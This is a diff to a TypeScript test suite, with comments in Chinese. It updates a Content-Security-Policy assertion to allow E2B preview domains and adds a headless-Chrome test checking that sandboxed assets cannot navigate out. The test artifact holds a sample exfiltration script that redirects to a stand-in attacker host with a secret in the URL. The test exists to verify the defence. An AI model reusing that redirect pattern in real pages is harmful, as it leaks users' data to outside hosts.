@@ -173,8 +173,8 @@ async function openBlobPopup(html: (exfilOrigin: string) => string, onRequest: (
 const INDEX_HTML = readFileSync(new URL("../index.html", import.meta.url), "utf8");
 const APP_CSP = /<meta\s+http-equiv="Content-Security-Policy"\s+content="([^"]+)"/.exec(INDEX_HTML)?.[1] ?? null;
 
-test("index.html 在 <meta charset> 之后声明 CSP：frame-src 'none'; img-src 'self' data: blob:", () => {
-  assert.equal(APP_CSP, "frame-src 'none'; img-src 'self' data: blob:");
+test("index.html 在 <meta charset> 之后声明 CSP：frame-src 只放行 E2B 预览域名；img-src 'self' data: blob:", () => {
+  assert.equal(APP_CSP, "frame-src https://*.e2b.app https://*.e2b.dev; img-src 'self' data: blob:");
   const head = INDEX_HTML.slice(0, INDEX_HTML.indexOf("</head>"));
   assert.ok(head.indexOf("charset") < head.indexOf("Content-Security-Policy"), "CSP meta 要放在 <meta charset> 之后");
 });
@@ -265,3 +265,49 @@ test(
     }
   },
 );
+
+/**
+ * 项目预览（2026-10-06）：主应用 frame-src 放行了 https://*.e2b.app / *.e2b.dev，让沙箱里运行的应用能内嵌预览。
+ * 资产的自我导航防线因此改由 AssetFrame 的外壳文档承担：AssetFrame 的 srcdoc 是 assetWindowHtml 外壳
+ * （自带 frame-src 'none'、零脚本），资产在内层 iframe 里——它导航自己时按外壳的 frame-src 检查，
+ * 连 E2B 域名也去不了；外壳与资产不同源，资产也导航不了外壳。
+ */
+test("主应用新 CSP 下的 AssetFrame：内联脚本照常运行；导航到 E2B 域名与本机外发地址都被挡住，没有发出请求", { skip }, async () => {
+  const { renderToStaticMarkup } = await import("react-dom/server");
+  const { createElement } = await import("react");
+  const { AssetFrame } = await import("../src/components/AssetFrame.tsx");
+  const hits: string[] = [];
+  const server = http.createServer((req, res) => {
+    hits.push(`${req.headers.host} ${req.url}`);
+    res.setHeader("content-type", "text/html; charset=utf-8");
+    res.end(`<!doctype html><html><head><meta charset="UTF-8" /><meta http-equiv="Content-Security-Policy" content="${APP_CSP}" /></head><body></body></html>`);
+  });
+  await new Promise<void>((resolve) => server.listen(0, "127.0.0.1", () => resolve()));
+  const port = (server.address() as any).port;
+  const browser = await chromium.launch({ executablePath: CHROME, headless: true, timeout: 120000, args: ["--no-first-run", "--disable-gpu"] });
+  try {
+    for (const target of ["https://8000-attacker.e2b.app/exfil?d=secret", `http://127.0.0.1:${port}/exfil`]) {
+      const page: any = await browser.newPage();
+      const requested: string[] = [];
+      page.on("request", (r: any) => requested.push(r.url()));
+      await page.goto(`http://127.0.0.1:${port}/`);
+      const artifact = `<!doctype html><body><script>parent.parent.postMessage("inline:ran", "*");setTimeout(function(){location.href=${JSON.stringify(target)}},200)</script></body>`;
+      const markup = renderToStaticMarkup(createElement(AssetFrame, { title: "t", content: artifact }));
+      await page.evaluate((html: string) => {
+        (window as any).__msgs = [];
+        window.addEventListener("message", (e) => (window as any).__msgs.push(e.data));
+        document.body.innerHTML = html;
+      }, markup);
+      await page.waitForTimeout(1500);
+      const msgs = await page.evaluate(() => (window as any).__msgs);
+      assert.deepEqual(msgs, ["inline:ran"], "资产内联脚本必须照常运行");
+      assert.ok(!requested.some((u) => u.startsWith(target.split("?")[0])), `资产导航到 ${target} 必须被挡住，实际请求：${JSON.stringify(requested)}`);
+      assert.ok(!page.frames().some((f: any) => f.url().startsWith(target.split("?")[0])), "不应该有 frame 真的跑到外发地址");
+      await page.close();
+    }
+    assert.ok(!hits.some((h) => h.includes("/exfil")), `本机外发地址不能收到请求：${JSON.stringify(hits)}`);
+  } finally {
+    await browser.close();
+    server.close();
+  }
+});
